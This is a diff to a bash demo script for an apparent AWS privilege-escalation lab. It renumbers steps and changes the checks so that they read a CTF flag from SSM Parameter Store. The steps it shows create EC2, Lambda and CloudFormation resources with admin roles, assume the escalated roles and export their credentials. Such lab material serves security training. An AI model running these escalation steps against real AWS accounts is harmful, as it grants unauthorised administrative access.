@@ -123,9 +123,9 @@ echo -e "${GREEN}✓ Successfully assumed role${NC}"
 ACCOUNT_ID=$(aws sts get-caller-identity --query 'Account' --output text 2>/dev/null)
 echo "Account ID: $ACCOUNT_ID"
 
-# [OBSERVATION] Step 3: Check current permissions
+# [OBSERVATION] Step 2: Check current permissions
 echo ""
-echo -e "${YELLOW}Step 3: Checking current permissions${NC}"
+echo -e "${YELLOW}Step 2: Checking current permissions${NC}"
 # Check what we can do currently
 echo "Current caller identity:"
 show_cmd "Attacker" "aws sts get-caller-identity"
@@ -133,8 +133,8 @@ aws sts get-caller-identity
 
 echo ""
 echo -e "${BLUE}=== EC2 Privilege Escalation Path ===${NC}"
-# [EXPLOIT] Step 4: Create EC2 instance with admin role
-echo -e "${YELLOW}Step 4: Creating EC2 instance with admin role${NC}"
+# [EXPLOIT] Step 3: Create EC2 instance with admin role
+echo -e "${YELLOW}Step 3: Creating EC2 instance with admin role${NC}"
 
 echo "EC2 Admin Role ARN: $EC2_ROLE_ARN"
 
@@ -189,8 +189,8 @@ echo -e "${GREEN}✓ EC2 instance created with admin role${NC}"
 
 echo ""
 echo -e "${BLUE}=== Lambda Privilege Escalation Path ===${NC}"
-# [EXPLOIT] Step 5: Create Lambda function with admin role
-echo -e "${YELLOW}Step 5: Creating Lambda function with admin role${NC}"
+# [EXPLOIT] Step 4: Create Lambda function with admin role
+echo -e "${YELLOW}Step 4: Creating Lambda function with admin role${NC}"
 
 echo "Lambda Admin Role ARN: $LAMBDA_ROLE_ARN"
 
@@ -268,8 +268,8 @@ echo -e "${GREEN}✓ Lambda function created and executed with admin role${NC}"
 
 echo ""
 echo -e "${BLUE}=== CloudFormation Privilege Escalation Path ===${NC}"
-# [EXPLOIT] Step 6: Create CloudFormation stack with admin role
-echo -e "${YELLOW}Step 6: Creating CloudFormation stack with admin role${NC}"
+# [EXPLOIT] Step 5: Create CloudFormation stack with admin role
+echo -e "${YELLOW}Step 5: Creating CloudFormation stack with admin role${NC}"
 
 echo "CloudFormation Admin Role ARN: $CF_ROLE_ARN"
 
@@ -317,9 +317,9 @@ fi
 echo -e "${GREEN}✓ CloudFormation stack created with admin role${NC}"
 
 
-# [OBSERVATION] Step 7: Verify privilege escalation
+# [OBSERVATION] Step 6: Verify privilege escalation
 echo ""
-echo -e "${YELLOW}Step 7: Verifying privilege escalation${NC}"
+echo -e "${YELLOW}Step 6: Verifying privilege escalation${NC}"
 echo "Waiting for all resources to be ready..."
 sleep 15
 echo "Checking for created admin roles..."
@@ -347,8 +347,8 @@ echo "Checking for created admin roles..."
 
 echo ""
 echo -e "${BLUE}=== Testing Role Assumption ===${NC}"
-# [OBSERVATION] Step 8: Test admin role access
-echo -e "${YELLOW}Step 8: Testing admin role access${NC}"
+# [OBSERVATION] Step 7: Test admin role access
+echo -e "${YELLOW}Step 7: Testing admin role access${NC}"
 
 # Test EC2 admin role (created by EC2 user-data payload)
 echo "Testing EC2 admin role..."
@@ -359,9 +359,9 @@ if [ -n "$EC2_CREDS" ]; then
     export AWS_ACCESS_KEY_ID=$(echo "$EC2_CREDS" | jq -r '.Credentials.AccessKeyId')
     export AWS_SECRET_ACCESS_KEY=$(echo "$EC2_CREDS" | jq -r '.Credentials.SecretAccessKey')
     export AWS_SESSION_TOKEN=$(echo "$EC2_CREDS" | jq -r '.Credentials.SessionToken')
-    USER_LIST=$(aws iam list-users --max-items 5 --query 'Users[].UserName' --output text 2>/dev/null)
-    if [ -n "$USER_LIST" ] && [ "$USER_LIST" != "None" ]; then
-        echo -e "${GREEN}✓ EC2 admin role works! Can list users: $USER_LIST${NC}"
+    FLAG_CHECK=$(aws ssm get-parameter --name /pathfinding-labs/flags/multiple-paths-combined-to-admin --query 'Parameter.Value' --output text 2>/dev/null)
+    if [ -n "$FLAG_CHECK" ] && [ "$FLAG_CHECK" != "None" ]; then
+        echo -e "${GREEN}✓ EC2 admin role works! Can read the CTF flag${NC}"
     else
         echo -e "${GREEN}✓ EC2 admin role works! (Admin access confirmed)${NC}"
     fi
@@ -378,9 +378,9 @@ if [ -n "$LAMBDA_CREDS" ]; then
     export AWS_ACCESS_KEY_ID=$(echo "$LAMBDA_CREDS" | jq -r '.Credentials.AccessKeyId')
     export AWS_SECRET_ACCESS_KEY=$(echo "$LAMBDA_CREDS" | jq -r '.Credentials.SecretAccessKey')
     export AWS_SESSION_TOKEN=$(echo "$LAMBDA_CREDS" | jq -r '.Credentials.SessionToken')
-    USER_LIST=$(aws iam list-users --max-items 5 --query 'Users[].UserName' --output text 2>/dev/null)
-    if [ -n "$USER_LIST" ] && [ "$USER_LIST" != "None" ]; then
-        echo -e "${GREEN}✓ Lambda admin role works! Can list users: $USER_LIST${NC}"
+    FLAG_CHECK=$(aws ssm get-parameter --name /pathfinding-labs/flags/multiple-paths-combined-to-admin --query 'Parameter.Value' --output text 2>/dev/null)
+    if [ -n "$FLAG_CHECK" ] && [ "$FLAG_CHECK" != "None" ]; then
+        echo -e "${GREEN}✓ Lambda admin role works! Can read the CTF flag${NC}"
     else
         echo -e "${GREEN}✓ Lambda admin role works! (Admin access confirmed)${NC}"
     fi
@@ -397,9 +397,9 @@ if [ -n "$CF_CREDS" ]; then
     export AWS_ACCESS_KEY_ID=$(echo "$CF_CREDS" | jq -r '.Credentials.AccessKeyId')
     export AWS_SECRET_ACCESS_KEY=$(echo "$CF_CREDS" | jq -r '.Credentials.SecretAccessKey')
     export AWS_SESSION_TOKEN=$(echo "$CF_CREDS" | jq -r '.Credentials.SessionToken')
-    USER_LIST=$(aws iam list-users --max-items 5 --query 'Users[].UserName' --output text 2>/dev/null)
-    if [ -n "$USER_LIST" ] && [ "$USER_LIST" != "None" ]; then
-        echo -e "${GREEN}✓ CloudFormation admin role works! Can list users: $USER_LIST${NC}"
+    FLAG_CHECK=$(aws ssm get-parameter --name /pathfinding-labs/flags/multiple-paths-combined-to-admin --query 'Parameter.Value' --output text 2>/dev/null)
+    if [ -n "$FLAG_CHECK" ] && [ "$FLAG_CHECK" != "None" ]; then
+        echo -e "${GREEN}✓ CloudFormation admin role works! Can read the CTF flag${NC}"
     else
         echo -e "${GREEN}✓ CloudFormation admin role works! (Admin access confirmed)${NC}"
     fi
@@ -407,11 +407,11 @@ else
     echo -e "${YELLOW}⚠ CloudFormation admin role not yet assumable (stack may still be completing)${NC}"
 fi
 
-# [EXPLOIT] Step 9: Capture the CTF flag using admin credentials
+# [EXPLOIT] Step 8: Capture the CTF flag using admin credentials
 # Assume the Lambda-created admin role (most reliably synchronous of the three paths)
 # and use those admin credentials to read the scenario flag from SSM Parameter Store.
 echo ""
-echo -e "${YELLOW}Step 9: Capturing CTF flag from SSM Parameter Store${NC}"
+echo -e "${YELLOW}Step 8: Capturing CTF flag from SSM Parameter Store${NC}"
 use_starting_creds
 LAMBDA_ADMIN_ROLE_ARN_FOR_FLAG="arn:aws:iam::${ACCOUNT_ID}:role/privesc-demo-lambda-admin-role"
 ADMIN_CREDS_FOR_FLAG=$(aws sts assume-role \
